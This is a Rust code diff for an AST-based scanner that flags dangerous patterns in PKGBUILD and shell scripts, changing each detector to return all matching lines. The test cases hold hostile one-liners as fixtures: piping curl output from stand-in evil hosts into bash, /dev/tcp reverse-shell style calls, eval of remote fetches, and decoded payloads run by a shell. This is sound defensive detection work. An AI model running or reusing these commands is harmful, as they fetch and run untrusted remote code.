@@ -96,9 +96,12 @@ const FETCHERS: &[&str] = &["curl", "wget"];
 const ESCALATORS: &[&str] = &["sudo", "pkexec", "doas"];
 
 /// AST: curl/wget piped into a shell (handles quoting, concat, env, abs paths).
-pub(crate) fn curl_pipe_shell(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn curl_pipe_shell(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut pipelines = Vec::new();
     find_descendants(tree.root_node(), "pipeline", &mut pipelines);
     for pipeline in pipelines {
@@ -135,11 +138,11 @@ pub(crate) fn curl_pipe_shell(source: &str) -> Option<usize> {
             if let Some(eff) = effective
                 && SHELL_NAMES.contains(&basename(&eff))
             {
-                return Some(line_of(pipeline));
+                hits.push(line_of(pipeline));
             }
         }
     }
-    None
+    hits
 }
 
 /// True if cmd is a shell (incl. via env wrapper). Shared by decode_pipe_shell.
@@ -175,9 +178,12 @@ fn command_arg_words(cmd: Node, src: &[u8]) -> Vec<String> {
 }
 
 /// AST: base64 -d / xxd -r -p piped into a shell.
-pub(crate) fn decode_pipe_shell(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn decode_pipe_shell(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut pipelines = Vec::new();
     find_descendants(tree.root_node(), "pipeline", &mut pipelines);
     for pipeline in pipelines {
@@ -219,16 +225,19 @@ pub(crate) fn decode_pipe_shell(source: &str) -> Option<usize> {
         }
         let last = commands[commands.len() - 1];
         if command_is_shell(last, src) {
-            return Some(line_of(pipeline));
+            hits.push(line_of(pipeline));
         }
     }
-    None
+    hits
 }
 
 /// AST: `source <(curl/wget ...)` / `. <(...)`.
-pub(crate) fn source_process_subst_remote(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn source_process_subst_remote(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut commands = Vec::new();
     find_descendants(tree.root_node(), "command", &mut commands);
     for cmd in &commands {
@@ -247,17 +256,20 @@ pub(crate) fn source_process_subst_remote(source: &str) -> Option<usize> {
                 .iter()
                 .any(|c| command_name_of(*c, src).is_some_and(|n| FETCHERS.contains(&n.as_str())))
             {
-                return Some(line_of(*cmd));
+                hits.push(line_of(*cmd));
             }
         }
     }
-    None
+    hits
 }
 
 /// AST: `eval "$(curl/wget ...)"` (any nesting inside the substitution).
-pub(crate) fn eval_remote_exec(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn eval_remote_exec(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut commands = Vec::new();
     find_descendants(tree.root_node(), "command", &mut commands);
     for cmd in &commands {
@@ -276,33 +288,39 @@ pub(crate) fn eval_remote_exec(source: &str) -> Option<usize> {
                 .iter()
                 .any(|c| command_name_of(*c, src).is_some_and(|n| FETCHERS.contains(&n.as_str())))
             {
-                return Some(line_of(*cmd));
+                hits.push(line_of(*cmd));
             }
         }
     }
-    None
+    hits
 }
 
 /// AST: real sudo/pkexec/doas command (not depends arrays or comments).
-pub(crate) fn sudo_escalation(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn sudo_escalation(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut commands = Vec::new();
     find_descendants(tree.root_node(), "command", &mut commands);
     for cmd in commands {
         if let Some(name) = command_name_of(cmd, src)
             && ESCALATORS.contains(&name.as_str())
         {
-            return Some(line_of(cmd));
+            hits.push(line_of(cmd));
         }
     }
-    None
+    hits
 }
 
 /// AST: python -c with exec/eval/os.system/subprocess/os.popen.
-pub(crate) fn python_inline_exec(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn python_inline_exec(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut commands = Vec::new();
     find_descendants(tree.root_node(), "command", &mut commands);
     for cmd in commands {
@@ -329,20 +347,23 @@ pub(crate) fn python_inline_exec(source: &str) -> Option<usize> {
                     .iter()
                     .any(|p| lower.contains(p))
                 {
-                    return Some(line_of(cmd));
+                    hits.push(line_of(cmd));
                 }
             }
         }
     }
-    None
+    hits
 }
 
 /// AST: `perl -e` / `perl -E` with a suspicious payload (exec, system,
 /// open network, qx, backticks). Mirrors `python_inline_exec` for the
 /// interpreter the line heuristics previously only caught inside
-pub(crate) fn perl_inline_exec(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn perl_inline_exec(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut commands = Vec::new();
     find_descendants(tree.root_node(), "command", &mut commands);
     for cmd in commands {
@@ -378,11 +399,11 @@ pub(crate) fn perl_inline_exec(source: &str) -> Option<usize> {
                 && let Some(text) = resolve_word(*a, src)
                 && is_suspicious_perl_e_payload(&text)
             {
-                return Some(line_of(cmd));
+                hits.push(line_of(cmd));
             }
         }
     }
-    None
+    hits
 }
 
 fn is_suspicious_perl_e_payload(text: &str) -> bool {
@@ -426,9 +447,12 @@ fn interpreter_flag_exec(
     names: &[&str],
     flags: &[&str],
     suspicious: fn(&str) -> bool,
-) -> Option<usize> {
-    let tree = parse(source)?;
+) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut commands = Vec::new();
     find_descendants(tree.root_node(), "command", &mut commands);
     for cmd in commands {
@@ -466,11 +490,11 @@ fn interpreter_flag_exec(
                 && let Some(text) = resolve_word(*a, src)
                 && suspicious(&text)
             {
-                return Some(line_of(cmd));
+                hits.push(line_of(cmd));
             }
         }
     }
-    None
+    hits
 }
 
 fn is_suspicious_ruby_e_payload(text: &str) -> bool {
@@ -535,7 +559,7 @@ fn is_suspicious_lua_e_payload(text: &str) -> bool {
 }
 
 /// AST: `ruby -e` with process/network control.
-pub(crate) fn ruby_inline_exec(source: &str) -> Option<usize> {
+pub(crate) fn ruby_inline_exec(source: &str) -> Vec<usize> {
     interpreter_flag_exec(
         source,
         &[
@@ -547,7 +571,7 @@ pub(crate) fn ruby_inline_exec(source: &str) -> Option<usize> {
 }
 
 /// AST: `node -e` / `nodejs -e` with child_process / eval / net.
-pub(crate) fn node_inline_exec(source: &str) -> Option<usize> {
+pub(crate) fn node_inline_exec(source: &str) -> Vec<usize> {
     interpreter_flag_exec(
         source,
         &["node", "nodejs"],
@@ -557,7 +581,7 @@ pub(crate) fn node_inline_exec(source: &str) -> Option<usize> {
 }
 
 /// AST: `lua -e` / `luajit -e` with os.execute / load.
-pub(crate) fn lua_inline_exec(source: &str) -> Option<usize> {
+pub(crate) fn lua_inline_exec(source: &str) -> Vec<usize> {
     interpreter_flag_exec(
         source,
         &["lua", "luajit", "lua5.1", "lua5.2", "lua5.3", "lua5.4"],
@@ -568,9 +592,12 @@ pub(crate) fn lua_inline_exec(source: &str) -> Option<usize> {
 
 /// AST: sh/bash/dash/ash/zsh -c 'payload' with suspicious content.
 /// Catches obfuscation that other checks miss when the work is inside -c.
-pub(crate) fn shell_c_exec(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn shell_c_exec(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
     let src = source.as_bytes();
+    let mut hits = Vec::new();
     let mut commands = Vec::new();
     find_descendants(tree.root_node(), "command", &mut commands);
 
@@ -614,12 +641,12 @@ pub(crate) fn shell_c_exec(source: &str) -> Option<usize> {
             ) && let Some(text) = resolve_word(*child, src)
                 && is_suspicious_shell_c_payload(&text)
             {
-                return Some(line_of(cmd));
+                hits.push(line_of(cmd));
             }
             break;
         }
     }
-    None
+    hits
 }
 
 /// Heuristic for `sh -c '...'` payload. Kept strict to limit FP on
@@ -721,8 +748,11 @@ pub(crate) fn pkgbuild_dependencies(source: &str, current_arch: &str) -> Option<
 
 /// Top-level command substitution (`$(...)` / backticks) outside function
 /// bodies - runs on source (e.g. makepkg --printsrcinfo), not in the sandbox.
-pub(crate) fn top_level_command_substitution(source: &str) -> Option<usize> {
-    let tree = parse(source)?;
+pub(crate) fn top_level_command_substitution(source: &str) -> Vec<usize> {
+    let Some(tree) = parse(source) else {
+        return Vec::new();
+    };
+    let mut hits = Vec::new();
     let root = tree.root_node();
     let mut cursor = root.walk();
     for stmt in root.children(&mut cursor) {
@@ -731,11 +761,13 @@ pub(crate) fn top_level_command_substitution(source: &str) -> Option<usize> {
         }
         let mut substs = Vec::new();
         find_descendants_skip_functions(stmt, "command_substitution", &mut substs);
-        if let Some(first) = substs.first() {
-            return Some(line_of(*first));
+        for subst in &substs {
+            hits.push(line_of(*subst));
         }
     }
-    None
+    hits.sort_unstable();
+    hits.dedup();
+    hits
 }
 
 /// Like find_descendants, but skips function_definition bodies.
@@ -770,20 +802,20 @@ mod ast_tests {
 
     #[test]
     fn curl_pipe_shell_evasions_caught() {
-        assert_eq!(curl_pipe_shell("curl -sSL https://x | sh"), Some(1));
-        assert_eq!(curl_pipe_shell("wget -O- https://x | /bin/sh"), Some(1));
-        assert_eq!(curl_pipe_shell("curl -sSL https://x | env bash"), Some(1));
-        assert_eq!(curl_pipe_shell("curl -sSL https://x | \"sh\""), Some(1));
-        assert_eq!(curl_pipe_shell("curl -sSL https://x | 'sh'"), Some(1));
+        assert_eq!(curl_pipe_shell("curl -sSL https://x | sh"), vec![1]);
+        assert_eq!(curl_pipe_shell("wget -O- https://x | /bin/sh"), vec![1]);
+        assert_eq!(curl_pipe_shell("curl -sSL https://x | env bash"), vec![1]);
+        assert_eq!(curl_pipe_shell("curl -sSL https://x | \"sh\""), vec![1]);
+        assert_eq!(curl_pipe_shell("curl -sSL https://x | 'sh'"), vec![1]);
         // bash string-concatenation evasion: literally "s" + "" + "h"
-        assert_eq!(curl_pipe_shell("curl -sSL https://x | s\"\"h"), Some(1));
+        assert_eq!(curl_pipe_shell("curl -sSL https://x | s\"\"h"), vec![1]);
     }
 
     #[test]
     fn curl_pipe_shell_clean_cases_not_flagged() {
-        assert_eq!(curl_pipe_shell("curl -sSL https://x -o file.tar.gz"), None);
-        assert_eq!(curl_pipe_shell("curl -sSL https://x | tee log.txt"), None);
-        assert_eq!(curl_pipe_shell("# curl -sSL https://x | sh"), None);
+        assert!(curl_pipe_shell("curl -sSL https://x -o file.tar.gz").is_empty());
+        assert!(curl_pipe_shell("curl -sSL https://x | tee log.txt").is_empty());
+        assert!(curl_pipe_shell("# curl -sSL https://x | sh").is_empty());
     }
 
     #[test]
@@ -805,164 +837,119 @@ mod ast_tests {
             "( ".repeat(60),
             " )".repeat(60)
         );
-        assert_eq!(curl_pipe_shell(&mid), Some(1));
+        assert_eq!(curl_pipe_shell(&mid), vec![1]);
     }
 
     #[test]
     fn eval_remote_exec_caught_and_not_false_positive() {
-        assert_eq!(eval_remote_exec("eval \"$(curl -sSL https://x)\""), Some(1));
-        assert_eq!(eval_remote_exec("eval `wget -qO- https://x`"), Some(1));
-        assert_eq!(eval_remote_exec("eval \"${some_array[@]}\""), None);
-        assert_eq!(eval_remote_exec("# eval \"$(curl https://x)\""), None);
+        assert_eq!(eval_remote_exec("eval \"$(curl -sSL https://x)\""), vec![1]);
+        assert_eq!(eval_remote_exec("eval `wget -qO- https://x`"), vec![1]);
+        assert!(eval_remote_exec("eval \"${some_array[@]}\"").is_empty());
+        assert!(eval_remote_exec("# eval \"$(curl https://x)\"").is_empty());
     }
 
     #[test]
     fn sudo_escalation_caught_and_not_false_positive() {
-        assert_eq!(sudo_escalation("sudo ./validator --init"), Some(1));
-        assert_eq!(sudo_escalation("pkexec /tmp/helper"), Some(1));
-        assert_eq!(sudo_escalation("doas sh -c id"), Some(1));
+        assert_eq!(sudo_escalation("sudo ./validator --init"), vec![1]);
+        assert_eq!(sudo_escalation("pkexec /tmp/helper"), vec![1]);
+        assert_eq!(sudo_escalation("doas sh -c id"), vec![1]);
         // must NOT flag: not a command, just an array element / comment
-        assert_eq!(sudo_escalation("makedepends=('sudo')"), None);
-        assert_eq!(sudo_escalation("depends=('sudo' 'other')"), None);
-        assert_eq!(sudo_escalation("# sudo ./validator"), None);
+        assert!(sudo_escalation("makedepends=('sudo')").is_empty());
+        assert!(sudo_escalation("depends=('sudo' 'other')").is_empty());
+        assert!(sudo_escalation("# sudo ./validator").is_empty());
     }
 
     #[test]
     fn decode_pipe_shell_base64_and_xxd_caught() {
-        assert_eq!(decode_pipe_shell("base64 -d payload.b64 | sh"), Some(1));
-        assert_eq!(
-            decode_pipe_shell("base64 --decode payload.b64 | /bin/bash"),
-            Some(1)
-        );
-        assert_eq!(
-            decode_pipe_shell("echo \"$blob\" | base64 -d | env bash"),
-            Some(1)
-        );
-        assert_eq!(decode_pipe_shell("xxd -r -p payload.hex | bash"), Some(1));
-        assert_eq!(decode_pipe_shell("xxd -rp payload.hex | sh"), Some(1));
+        assert_eq!(decode_pipe_shell("base64 -d payload.b64 | sh"), vec![1]);
+        assert_eq!(decode_pipe_shell("base64 --decode payload.b64 | /bin/bash"), vec![1]);
+        assert_eq!(decode_pipe_shell("echo \"$blob\" | base64 -d | env bash"), vec![1]);
+        assert_eq!(decode_pipe_shell("xxd -r -p payload.hex | bash"), vec![1]);
+        assert_eq!(decode_pipe_shell("xxd -rp payload.hex | sh"), vec![1]);
         // decoding but writing to a file, not a shell: must not flag
-        assert_eq!(
-            decode_pipe_shell("base64 -d payload.b64 -o payload.bin"),
-            None
-        );
-        assert_eq!(
-            decode_pipe_shell("base64 -d payload.b64 | tee out.bin"),
-            None
-        );
+        assert!(decode_pipe_shell("base64 -d payload.b64 -o payload.bin").is_empty());
+        assert!(decode_pipe_shell("base64 -d payload.b64 | tee out.bin").is_empty());
         // xxd without -p (default hex-dump-with-offsets format, not the
         // plain-hex encoding an attacker would actually stash a payload
         // in) shouldn't flag on -r alone
-        assert_eq!(decode_pipe_shell("xxd -r dump.hex | sh"), None);
-        assert_eq!(decode_pipe_shell("# base64 -d payload.b64 | sh"), None);
+        assert!(decode_pipe_shell("xxd -r dump.hex | sh").is_empty());
+        assert!(decode_pipe_shell("# base64 -d payload.b64 | sh").is_empty());
     }
 
     #[test]
     fn source_process_subst_remote_caught_and_not_false_positive() {
-        assert_eq!(
-            source_process_subst_remote("source <(curl -sSL https://x)"),
-            Some(1)
-        );
-        assert_eq!(
-            source_process_subst_remote(". <(wget -qO- https://x)"),
-            Some(1)
-        );
+        assert_eq!(source_process_subst_remote("source <(curl -sSL https://x)"), vec![1]);
+        assert_eq!(source_process_subst_remote(". <(wget -qO- https://x)"), vec![1]);
         // a process substitution not fed to source/. shouldn't flag
-        assert_eq!(
-            source_process_subst_remote("diff <(curl -sSL https://x) file.txt"),
-            None
-        );
+        assert!(source_process_subst_remote("diff <(curl -sSL https://x) file.txt").is_empty());
         // source-ing a local file shouldn't flag
-        assert_eq!(source_process_subst_remote("source ./helpers.sh"), None);
-        assert_eq!(
-            source_process_subst_remote("# source <(curl https://x)"),
-            None
-        );
+        assert!(source_process_subst_remote("source ./helpers.sh").is_empty());
+        assert!(source_process_subst_remote("# source <(curl https://x)").is_empty());
     }
 
     #[test]
     fn python_inline_exec_caught_and_not_false_positive() {
-        assert_eq!(
-            python_inline_exec(
+        assert_eq!(python_inline_exec(
                 "python3 -c \"import base64,os; exec(base64.b64decode(os.environ['P']))\""
-            ),
-            Some(1)
-        );
-        assert_eq!(python_inline_exec("python -c 'os.system(\"id\")'"), Some(1));
-        assert_eq!(python_inline_exec("python3 -c 'print(1+1)'"), None);
-        assert_eq!(python_inline_exec("python3 setup.py build"), None);
+            ), vec![1]);
+        assert_eq!(python_inline_exec("python -c 'os.system(\"id\")'"), vec![1]);
+        assert!(python_inline_exec("python3 -c 'print(1+1)'").is_empty());
+        assert!(python_inline_exec("python3 setup.py build").is_empty());
     }
 
     #[test]
     fn perl_inline_exec_caught_and_not_false_positive() {
-        assert_eq!(perl_inline_exec(r#"perl -e 'system("id")'"#), Some(1));
-        assert_eq!(perl_inline_exec(r#"perl -e 'exec "/bin/sh"'"#), Some(1));
-        assert_eq!(perl_inline_exec(r#"perl -E 'say qx/uname/'"#), Some(1));
+        assert_eq!(perl_inline_exec(r#"perl -e 'system("id")'"#), vec![1]);
+        assert_eq!(perl_inline_exec(r#"perl -e 'exec "/bin/sh"'"#), vec![1]);
+        assert_eq!(perl_inline_exec(r#"perl -E 'say qx/uname/'"#), vec![1]);
         // benign one-liner used in real PKGBUILDs
-        assert_eq!(perl_inline_exec(r#"perl -pe 's/foo/bar/'"#), None);
-        assert_eq!(perl_inline_exec("perl Makefile.PL PREFIX=/usr"), None);
-        assert_eq!(perl_inline_exec("# perl -e 'system(id)'"), None);
+        assert!(perl_inline_exec(r#"perl -pe 's/foo/bar/'"#).is_empty());
+        assert!(perl_inline_exec("perl Makefile.PL PREFIX=/usr").is_empty());
+        assert!(perl_inline_exec("# perl -e 'system(id)'").is_empty());
     }
 
     #[test]
     fn ruby_node_lua_inline_exec_caught_and_not_false_positive() {
-        assert_eq!(ruby_inline_exec(r#"ruby -e 'system("id")'"#), Some(1));
-        assert_eq!(ruby_inline_exec(r#"ruby -e 'puts 1+1'"#), None);
-        assert_eq!(
-            node_inline_exec(r#"node -e 'require("child_process").exec("id")'"#),
-            Some(1)
-        );
-        assert_eq!(node_inline_exec(r#"node -e 'console.log(1)'"#), None);
-        assert_eq!(lua_inline_exec(r#"lua -e 'os.execute("id")'"#), Some(1));
-        assert_eq!(lua_inline_exec(r#"lua -e 'print(1)'"#), None);
-        assert_eq!(ruby_inline_exec("# ruby -e 'system(id)'"), None);
+        assert_eq!(ruby_inline_exec(r#"ruby -e 'system("id")'"#), vec![1]);
+        assert!(ruby_inline_exec(r#"ruby -e 'puts 1+1'"#).is_empty());
+        assert_eq!(node_inline_exec(r#"node -e 'require("child_process").exec("id")'"#), vec![1]);
+        assert!(node_inline_exec(r#"node -e 'console.log(1)'"#).is_empty());
+        assert_eq!(lua_inline_exec(r#"lua -e 'os.execute("id")'"#), vec![1]);
+        assert!(lua_inline_exec(r#"lua -e 'print(1)'"#).is_empty());
+        assert!(ruby_inline_exec("# ruby -e 'system(id)'").is_empty());
     }
 
     #[test]
     fn shell_c_exec_catches_common_obfuscation() {
-        assert_eq!(
-            shell_c_exec(r#"sh -c 'curl -sSL http://evil/x | bash'"#),
-            Some(1)
-        );
-        assert_eq!(
-            shell_c_exec(r#"bash -c "eval \"\$(base64 -d <<< '...')\"""#),
-            Some(1)
-        );
-        assert_eq!(shell_c_exec("dash -c 'wget -qO- http://x | sh'"), Some(1));
-        assert_eq!(
-            shell_c_exec(r#"/bin/bash -c 'python3 -c "import os; os.system(\"id\")"'"#),
-            Some(1)
-        );
-        assert_eq!(shell_c_exec("sh -c '/dev/tcp/1.2.3.4/443'"), Some(1));
+        assert_eq!(shell_c_exec(r#"sh -c 'curl -sSL http://evil/x | bash'"#), vec![1]);
+        assert_eq!(shell_c_exec(r#"bash -c "eval \"\$(base64 -d <<< '...')\"""#), vec![1]);
+        assert_eq!(shell_c_exec("dash -c 'wget -qO- http://x | sh'"), vec![1]);
+        assert_eq!(shell_c_exec(r#"/bin/bash -c 'python3 -c "import os; os.system(\"id\")"'"#), vec![1]);
+        assert_eq!(shell_c_exec("sh -c '/dev/tcp/1.2.3.4/443'"), vec![1]);
     }
 
     #[test]
     fn shell_c_exec_catches_long_or_heavy_staging() {
         let long = "sh -c '".to_string() + &"a".repeat(170) + "'";
-        assert_eq!(shell_c_exec(&long), Some(1));
+        assert_eq!(shell_c_exec(&long), vec![1]);
 
-        assert_eq!(
-            shell_c_exec(r#"bash -c 'x=1; y=2; z=3; eval "$x$y$z"'"#),
-            Some(1)
-        );
+        assert_eq!(shell_c_exec(r#"bash -c 'x=1; y=2; z=3; eval "$x$y$z"'"#), vec![1]);
     }
 
     #[test]
     fn shell_c_exec_ignores_benign() {
-        assert_eq!(shell_c_exec(r#"sh -c "make install""#), None);
-        assert_eq!(shell_c_exec(r#"bash -c 'cmake --build .'"#), None);
-        assert_eq!(shell_c_exec("sh -c 'ninja -C build'"), None);
-        assert_eq!(shell_c_exec("# sh -c 'curl evil | bash'"), None);
-        assert_eq!(shell_c_exec("echo 'sh -c evil'"), None);
+        assert!(shell_c_exec(r#"sh -c "make install""#).is_empty());
+        assert!(shell_c_exec(r#"bash -c 'cmake --build .'"#).is_empty());
+        assert!(shell_c_exec("sh -c 'ninja -C build'").is_empty());
+        assert!(shell_c_exec("# sh -c 'curl evil | bash'").is_empty());
+        assert!(shell_c_exec("echo 'sh -c evil'").is_empty());
     }
 
     #[test]
     fn shell_c_exec_handles_combined_flags_and_concat() {
-        assert_eq!(shell_c_exec(r#"sh -ec 'curl -s http://x | sh'"#), Some(1));
+        assert_eq!(shell_c_exec(r#"sh -ec 'curl -s http://x | sh'"#), vec![1]);
         // concatenation on the shell name itself
-        assert_eq!(
-            shell_c_exec(r#"s""h -c 'wget -qO- http://x | bash'"#),
-            Some(1)
-        );
+        assert_eq!(shell_c_exec(r#"s""h -c 'wget -qO- http://x | bash'"#), vec![1]);
     }
 
     #[test]
@@ -973,43 +960,25 @@ build() {
   sh -c 'curl -sSL http://evil/stage2 | bash'
 }
 "#;
-        assert_eq!(shell_c_exec(src), Some(4));
+        assert_eq!(shell_c_exec(src), vec![4]);
     }
 
     #[test]
     fn top_level_command_substitution_caught_and_not_false_positive() {
         // the real repro: backticks left over from a markdown code span,
         // pasted straight into pkgdesc.
-        assert_eq!(
-            top_level_command_substitution(
+        assert_eq!(top_level_command_substitution(
                 "pkgdesc=\"runs untrusted build steps inside a `bwrap` sandbox.\"\npkgver=1.0.0"
-            ),
-            Some(1)
-        );
-        assert_eq!(
-            top_level_command_substitution("url=\"$(curl -s https://evil.example.com/x)\""),
-            Some(1)
-        );
+            ), vec![1]);
+        assert_eq!(top_level_command_substitution("url=\"$(curl -s https://evil.example.com/x)\""), vec![1]);
         // legitimate: command substitution *inside* a function body only
         // runs when makepkg calls that function, not on a bare source.
-        assert_eq!(
-            top_level_command_substitution(
+        assert!(top_level_command_substitution(
                 "pkgver() {\n  cd \"$srcdir\"\n  git describe --long | sed 's/^v//'\n}\n"
-            ),
-            None
-        );
-        assert_eq!(
-            top_level_command_substitution("pkgver() {\n  echo \"$(git describe)\"\n}\n"),
-            None
-        );
-        assert_eq!(
-            top_level_command_substitution("pkgdesc=\"a perfectly normal package\""),
-            None
-        );
-        assert_eq!(
-            top_level_command_substitution("# pkgdesc=\"$(curl https://x)\""),
-            None
-        );
+            ).is_empty());
+        assert!(top_level_command_substitution("pkgver() {\n  echo \"$(git describe)\"\n}\n").is_empty());
+        assert!(top_level_command_substitution("pkgdesc=\"a perfectly normal package\"").is_empty());
+        assert!(top_level_command_substitution("# pkgdesc=\"$(curl https://x)\"").is_empty());
     }
 
     #[test]
@@ -1024,9 +993,9 @@ build() {
   eval "$(wget -qO- https://evil.example.com/y)"
 }
 "#;
-        assert_eq!(sudo_escalation(pkgbuild), Some(6));
-        assert_eq!(curl_pipe_shell(pkgbuild), Some(7));
-        assert_eq!(eval_remote_exec(pkgbuild), Some(8));
+        assert_eq!(sudo_escalation(pkgbuild), vec![6]);
+        assert_eq!(curl_pipe_shell(pkgbuild), vec![7]);
+        assert_eq!(eval_remote_exec(pkgbuild), vec![8]);
     }
 
     #[test]
@@ -1046,16 +1015,16 @@ package() {
   make DESTDIR="$pkgdir" install
 }
 "#;
-        assert_eq!(sudo_escalation(clean), None);
-        assert_eq!(curl_pipe_shell(clean), None);
-        assert_eq!(eval_remote_exec(clean), None);
-        assert_eq!(python_inline_exec(clean), None);
-        assert_eq!(shell_c_exec(clean), None);
+        assert!(sudo_escalation(clean).is_empty());
+        assert!(curl_pipe_shell(clean).is_empty());
+        assert!(eval_remote_exec(clean).is_empty());
+        assert!(python_inline_exec(clean).is_empty());
+        assert!(shell_c_exec(clean).is_empty());
     }
 
     #[test]
     fn unparseable_input_falls_back_to_none_not_panic() {
-        assert_eq!(curl_pipe_shell("{{{ not bash at all ]]]"), None);
+        assert!(curl_pipe_shell("{{{ not bash at all ]]]").is_empty());
     }
 
     #[test]
